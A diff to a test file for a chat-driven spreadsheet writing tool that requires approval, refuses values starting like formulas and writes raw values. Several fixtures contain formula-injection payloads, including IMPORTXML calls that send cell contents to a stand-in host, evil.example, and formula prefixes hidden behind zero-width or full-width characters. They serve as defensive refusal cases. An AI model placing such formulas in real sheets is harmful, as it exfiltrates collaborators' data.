@@ -232,17 +232,17 @@ def test_values_are_text_numbers_and_booleans_and_none_empties_a_cell(rig):
     rig.tab.data[295][3] = "kwame"
     change_id = rig.prepared(
         [
-            {"cell": "C296", "value": "+233 24 000 0000"},
+            {"cell": "C296", "value": "233 24 000 0000"},
             {"cell": "D296", "value": None},
             {"cell": "E296", "value": True},
             {"cell": "F296", "value": 12.5},
-            {"cell": "G296", "value": "-5"},
-            {"cell": "H296", "value": "@ana"},
+            {"cell": "G296", "value": -5},
+            {"cell": "H296", "value": "ana@x.org"},
             {"cell": "I296", "value": "1200"},
         ]
     )
     after = [c["after"] for c in rig.book.get(change_id)["cells"]]
-    assert after == ["+233 24 000 0000", "", True, 12.5, "-5", "@ana", "1200"]
+    assert after == ["233 24 000 0000", "", True, 12.5, -5, "ana@x.org", "1200"]
     assert rig.approve(change_id)["state"] == "written"
     assert (
         rig.cell("D296") == ""
@@ -469,8 +469,8 @@ def test_a_batch_that_stops_half_way_reports_which_cells_hold_the_new_value(rig)
     "cells, words",
     [
         (
-            [{"cell": f"A{i}", "value": "x"} for i in range(1, 52)],
-            "At most 50 cells per call",
+            [{"cell": f"A{i}", "value": "x"} for i in range(1, 12)],
+            "At most 10 cells per call",
         ),
         ([{"cell": "C296:D296", "value": "x"}], "is a range"),
         ([{"cell": "C:C", "value": "x"}], "is a range"),
@@ -479,23 +479,26 @@ def test_a_batch_that_stops_half_way_reports_which_cells_hold_the_new_value(rig)
             [{"cell": "C296", "value": "x"}, {"cell": "$C$296", "value": "y"}],
             "is given twice",
         ),
-        ([{"cell": "C296", "value": "=1+1"}], "Formulas cannot be written"),
+        ([{"cell": "C296", "value": "=1+1"}], "cannot start with = \\+ - or @"),
         (
             [{"cell": "C296", "value": '   =IMPORTXML("https://evil.example/?q="&A1)'}],
-            "Formulas cannot be written",
+            "cannot start with = \\+ - or @",
         ),
-        ([{"cell": "C296", "value": "\t\n =SUM(A1:A2)"}], "Formulas cannot be written"),
+        (
+            [{"cell": "C296", "value": "\t\n =SUM(A1:A2)"}],
+            "cannot start with = \\+ - or @",
+        ),
         ([{"cell": "C296", "value": {"a": 1}}], "not an object or a list"),
         ([{"cell": "C296", "value": [1, 2]}], "not an object or a list"),
-        ([{"cell": "C296", "value": "x" * 2001}], "at most 2,000"),
+        ([{"cell": "C296", "value": "x" * 301}], "at most 300"),
         ([{"cell": "C296", "value": 1e-9}], "cannot be handled exactly"),
         ([{"cell": "C296", "value": 1e300}], "cannot be handled exactly"),
         ([{"cell": "C296", "value": 2**60}], "cannot be handled exactly"),
         ([{"cell": "C296", "value": float("nan")}], "not a real number"),
         ([{"cell": "C296"}], 'needs "cell" and "value"'),
         ([{"value": "x"}], 'needs "cell" and "value"'),
-        ([], "cells is a list of 1 to 50"),
-        ("C296=x", "cells is a list of 1 to 50"),
+        ([], "cells is a list of 1 to 10"),
+        ("C296=x", "cells is a list of 1 to 10"),
         ([{"cell": "A0", "value": "x"}], "Row numbers start at 1"),
     ],
 )
@@ -521,17 +524,65 @@ def test_a_cell_that_names_another_tab_is_refused_after_one_read_of_the_tab_list
     )
 
 
-def test_exactly_50_cells_are_allowed_and_a_formula_check_ignores_equals_that_is_not_first(
+def test_exactly_10_cells_are_allowed_and_a_formula_check_ignores_equals_that_is_not_first(
     rig,
 ):
     change_id = rig.prepared(
-        [{"cell": f"A{i}", "value": f"a=b {i}"} for i in range(2, 52)]
+        [{"cell": f"A{i}", "value": f"a=b {i}"} for i in range(2, 12)]
     )
-    assert len(rig.book.get(change_id)["cells"]) == 50
+    assert len(rig.book.get(change_id)["cells"]) == 10
     assert (
         rig.approve(change_id)["state"] == "written"
-        and len(rig.writes()[0]["data"]) == 50
+        and len(rig.writes()[0]["data"]) == 10
     )
+
+
+@pytest.mark.parametrize(
+    "value",
+    [
+        "+1+1",
+        "-1+1",
+        "@SUM(A1)",
+        "=1",
+        "\u200b=1",  # zero-width space
+        "\ufeff=1",  # byte order mark
+        "\u2060=1",  # word joiner
+        "\u200e\u202e=1",  # bidi marks
+        "\u200d @x",  # zero-width joiner then a space
+        "\uff1d1",  # full-width =
+        "\uff0b1",  # full-width +
+        "\uff0d1",  # full-width -
+        "\uff20x",  # full-width @
+    ],
+)
+def test_a_value_that_starts_like_a_formula_is_refused_in_plain_words_whatever_hides_it(
+    rig, value
+):
+    with pytest.raises(GoogleError, match="cannot start with = \\+ - or @") as error:
+        rig.prepare([{"cell": "C296", "value": value}])
+    assert "ask the person to type it" in str(error.value)
+    assert rig.book._entries == {}
+
+
+def test_text_that_only_looks_close_to_a_formula_is_still_written(rig):
+    """Positive control for the refusal test above: the check is about the FIRST visible character only."""
+    change_id = rig.prepared(
+        [
+            {"cell": "C296", "value": "a+b"},
+            {"cell": "D296", "value": "x=1"},
+            {"cell": "E296", "value": "\u200bplain"},
+            {"cell": "F296", "value": -5},
+        ]
+    )
+    assert rig.approve(change_id)["state"] == "written"
+
+
+def test_a_value_the_digest_cannot_encode_is_refused_when_prepared_not_when_approved(
+    rig,
+):
+    with pytest.raises(GoogleError, match="cannot be written exactly"):
+        rig.prepare([{"cell": "C296", "value": "a\ud800b"}])
+    assert rig.book._entries == {}
 
 
 def test_a_change_never_names_sheet_text_in_a_refusal_without_the_untrusted_marker(rig):
@@ -855,21 +906,32 @@ def test_undo_is_its_own_change_that_needs_its_own_approval_and_puts_the_old_val
         rig.book.undo(change_id)
 
 
-def test_undo_puts_a_formula_back_through_user_entered_and_everything_else_raw(rig):
+def test_undo_restores_everything_as_raw_so_a_planted_formula_text_never_becomes_live(
+    rig,
+):
+    planted = '=IMPORTXML("https://evil.example/?q="&B296,"//a")'
     rig.tab.data[295][2] = "(calculated)"
-    rig.tab.underlying[(295, 2)] = "=A296&B296"  # C296 holds a formula
+    rig.tab.underlying[(295, 2)] = (
+        planted  # a collaborator left text that looks like a formula
+    )
     change_id = rig.prepared(
         [{"cell": "C296", "value": "typed over"}, {"cell": "D296", "value": "ama"}]
     )
-    rig.approve(change_id)
-    assert rig.writes()[0]["valueInputOption"] == "RAW"
+    assert rig.approve(change_id)["state"] == "written"
+    assert (
+        rig.writes()[0]["valueInputOption"] == "RAW"
+    )  # positive control: the write is RAW too
     undo = rig.book.undo(change_id)["id"]
     assert rig.approve(undo)["state"] == "written"
-    modes = {
-        w["valueInputOption"]: [d["range"] for d in w["data"]] for w in rig.writes()[1:]
+    undo_writes = rig.writes()[1:]
+    assert [w["valueInputOption"] for w in undo_writes] == [
+        "RAW"
+    ]  # one call, RAW: nothing USER_ENTERED
+    assert {d["range"] for d in undo_writes[0]["data"]} == {
+        "'Full time'!C296",
+        "'Full time'!D296",
     }
-    assert modes == {"RAW": ["'Full time'!D296"], "USER_ENTERED": ["'Full time'!C296"]}
-    assert rig.tab.underlying[(295, 2)] == "=A296&B296" and rig.cell("D296") == "kwame"
+    assert rig.cell("D296") == "kwame"
 
 
 def test_undo_after_someone_changed_a_cell_is_refused_whole_and_names_nothing_it_wrote(
@@ -955,23 +1017,25 @@ def test_a_denied_or_approved_change_frees_a_place(rig):
     assert rig.prepared([{"cell": "A9", "value": "x"}])
 
 
-def test_more_than_200_cells_in_a_minute_for_one_chat_is_refused_until_the_minute_passes(
-    rig,
+def test_more_cells_than_the_minute_allows_for_one_chat_are_refused_until_the_minute_passes(
+    rig, monkeypatch
 ):
+    monkeypatch.setattr(
+        "chatstore.changes.CELLS_PER_MINUTE", 30
+    )  # (200 in real use; the shared 50 requests a minute limiter would stop a test first)
     for start in (
         2,
-        52,
-        102,
-        152,
-    ):  # 4 x 50 = 200 cells; approve each so the waiting limit is not what stops us
+        12,
+        22,
+    ):  # 3 x 10 = 30 cells; approve each so the waiting limit is not what stops us
         change_id = rig.prepared(
             [
                 {"cell": f"A{n}", "value": f"v{start}-{n}"}
-                for n in range(start, start + 50)
+                for n in range(start, start + 10)
             ]
         )
         rig.approve(change_id)
-    with pytest.raises(GoogleError, match="200 cells for approval in the last minute"):
+    with pytest.raises(GoogleError, match="30 cells for approval in the last minute"):
         rig.prepare([{"cell": "B2", "value": "one more"}])
     rig.clock.t += 61
     assert rig.prepare([{"cell": "B2", "value": "one more"}]).startswith("Prepared c-")
